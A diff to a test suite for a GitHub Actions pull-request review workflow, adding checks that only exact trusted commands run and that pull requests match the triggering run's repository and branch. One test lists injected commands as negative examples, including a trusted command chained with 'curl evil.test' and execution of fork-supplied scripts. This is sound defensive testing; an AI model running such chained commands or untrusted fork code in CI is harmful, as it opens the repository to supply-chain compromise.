@@ -60,7 +60,10 @@ class FakeGitHub:
             "head_sha": HEAD,
             "head_branch": "feature",
             "created_at": "2026-12-14T00:00:00Z",
-            "head_repository": {"full_name": FORK, "owner": {"login": "contributor"}},
+            "head_repository": {
+                "full_name": (self.pull["head"]["repo"] or {"full_name": FORK})["full_name"],
+                "owner": {"login": "contributor"},
+            },
             **extra,
         }
 
@@ -559,12 +562,19 @@ def test_only_the_scan_job_sees_the_token_and_it_cannot_write(workflow):
     ]
 
 
+TRUSTED_COMMANDS = {
+    "python3 -I .github/scripts/sonar_review.py resolve",
+    "python3 -I trusted/.github/scripts/sonar_review.py prepare",
+    "python3 -I .github/scripts/sonar_review.py report",
+}
+
+
 def test_nothing_untrusted_is_interpolated_or_executed(workflow):
     for job in workflow["jobs"].values():
         for step in job["steps"]:
             if "run" in step:
                 assert "${{" not in step["run"]
-                assert step["run"].startswith("python3 -I ")
+                assert step["run"] in TRUSTED_COMMANDS
                 assert "pr-sources" not in step["run"]
             if "uses" in step:
                 assert len(step["uses"].split("@")[1]) == 40
@@ -669,6 +679,55 @@ def test_a_deleted_forks_pull_request_is_refused_before_any_coverage_lookup_or_q
     assert resolve(api, "comment", run_id=201) is None
     assert api.states.count(("error", "unavailable")) == 1  # a repeat adds no status
     assert review.find_pull(api, REPO, api.run(head_repository=None)) is None
+
+
+def test_the_workflow_runs_only_the_exact_trusted_commands(workflow):
+    commands = [s["run"] for j in workflow["jobs"].values() for s in j["steps"] if "run" in s]
+    assert sorted(commands) == sorted(TRUSTED_COMMANDS)
+    for unintended in (
+        "python3 -I .github/scripts/sonar_review.py resolve && ./pr-sources/run.sh",
+        "python3 -I pr-sources/.github/scripts/sonar_review.py prepare",
+        "python3 -I .github/scripts/sonar_review.py resolve; curl evil.test",
+    ):
+        assert unintended.startswith("python3 -I ") and unintended not in TRUSTED_COMMANDS
+
+
+@pytest.mark.parametrize(
+    "change",
+    [
+        {"ref": "other-branch"},
+        {"repo": {"full_name": "someone-else/emhass"}},
+        {"repo": None},
+    ],
+)
+def test_the_pull_request_must_come_from_the_triggering_runs_repository_and_branch(change):
+    api = FakeGitHub()
+    triggering = api.run()
+    assert review.find_pull(api, REPO, triggering) is not None
+    api.pull["head"] = {**api.pull["head"], **change}  # the list and the detail both disagree
+    assert review.find_pull(api, REPO, triggering) is None
+    assert (
+        review.resolve(api, "workflow_run", {"workflow_run": triggering}, repo=REPO, run_id=200)
+        is None
+    )
+    assert api.statuses == []
+
+
+def test_a_conflict_replaces_a_queued_status_and_corrects_only_an_existing_reply():
+    api = FakeGitHub(coverage="in_progress")
+    assert resolve(api, "comment") is None  # queued, with a reply
+    api.pull["mergeable"] = False
+    assert resolve(api, run_id=201) is None  # automatic: corrects the reply, adds none
+    assert api.states == [("pending", "waiting"), ("error", "unavailable")]
+    assert len(api.comments) == 1 and "conflicts" in api.comments[0]["body"]
+    assert resolve(api, "comment", run_id=202) is None
+    assert api.states.count(("error", "unavailable")) == 1  # a repeat adds no status
+    quiet = FakeGitHub(coverage="in_progress")
+    resolve(quiet, "comment")
+    quiet.comments.clear()
+    quiet.pull["mergeable"] = False
+    assert resolve(quiet, run_id=203) is None and quiet.comments == []  # no unsolicited comment
+    assert quiet.states[-1] == ("error", "unavailable")
 
 
 def test_a_run_of_the_same_commit_on_another_branch_is_not_this_pull_requests_run():
